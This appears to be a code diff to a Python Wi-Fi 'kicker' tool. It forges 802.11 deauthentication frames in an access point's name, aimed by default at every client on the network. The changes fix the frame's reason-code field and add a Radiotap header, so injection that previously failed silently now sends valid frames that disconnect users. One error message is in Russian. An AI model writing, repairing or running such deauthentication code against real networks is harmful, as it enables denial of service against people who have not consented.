@@ -31,6 +31,7 @@ dropped this way.
 from __future__ import annotations
 
 import re
+import struct
 import threading
 import time
 from dataclasses import dataclass
@@ -66,6 +67,10 @@ class InjectionUnavailable(RuntimeError):
 #: it -- the frame on the air is then malformed, the client ignores it, and the
 #: send reports success.
 RAW_DOT11_DLT = frozenset({105, 127, 163})
+
+#: Minimal 8-byte Radiotap header (version=0, pad=0, length=8 LE, present=0)
+#: required when injecting on DLT_IEEE802_11_RADIOTAP (127) interfaces.
+RADIOTAP_MIN_HEADER = b"\x00\x00\x08\x00\x00\x00\x00\x00"
 
 
 @dataclass
@@ -185,12 +190,11 @@ def open_kicker(iface, *, probe: bool = False) -> Kicker:
 def build_frame(bssid: str, reason: int = REASON_CODE, client: str = "ff:ff:ff:ff:ff:ff") -> bytes:
     """A deauthentication frame claiming to come from ``bssid``, aimed at ``client``.
 
-    Twenty-five bytes, built from the raw octets rather than through scapy's
-    layers: the frame is nine fixed fields with known offsets, and depending on a
-    packet stack to say "25 bytes" buys nothing here. Type/subtype 0/12 is
-    management + deauthentication; the sender is the access point, so whoever
-    receives it reads it as the access point forgetting about it -- which is
-    exactly what it means.
+    Twenty-six bytes, built from the raw octets rather than through scapy's
+    layers: 24-byte 802.11 management header plus 2-byte little-endian reason
+    code. Type/subtype 0/12 is management + deauthentication; the sender is the
+    access point, so whoever receives it reads it as the access point forgetting
+    about it -- which is exactly what it means.
 
     ``client`` defaults to the broadcast address, which every client on the
     network hears -- the only option when nothing is known about who is on
@@ -205,7 +209,7 @@ def build_frame(bssid: str, reason: int = REASON_CODE, client: str = "ff:ff:ff:f
         bssid_raw,             # address 2: the access point's BSSID
         bssid_raw,             # address 3: the access point's BSSID
         b"\x00\x00",           # sequence control
-        bytes((reason,)),
+        struct.pack("<H", reason),
     ))
 
 
@@ -233,10 +237,11 @@ def send(kicker: Kicker, bssid: str, count: int = BURST, clients: tuple[str, ...
         normalized = normalize_bssid(client)
         if normalized and normalized != target:
             targets.append(normalized)
+    prefix = RADIOTAP_MIN_HEADER if kicker.datalink == 127 else b""
     sent = 0
     for _ in range(max(1, count)):
         for client in targets:
-            frame = build_frame(target, client=client)
+            frame = prefix + build_frame(target, client=client)
             written = kicker.handle.send(frame)  # type: ignore[union-attr]
             if written is not None and written < len(frame):
                 raise OSError(f"адаптер принял {written} из {len(frame)} байт")
